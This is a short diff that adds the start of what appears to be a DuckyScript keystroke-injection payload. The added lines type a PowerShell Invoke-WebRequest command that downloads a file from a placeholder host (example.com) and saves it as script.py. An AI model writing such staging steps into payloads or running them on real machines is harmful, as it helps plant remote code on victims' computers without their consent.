@@ -1,0 +1,4 @@
+DEFINE SCRIPT-PY-LINK example.com
+STRING Invoke-WebRequest -Uri "
+STRING SCRIPT-PY-LINK
+STRING " -OutFile "script.py"
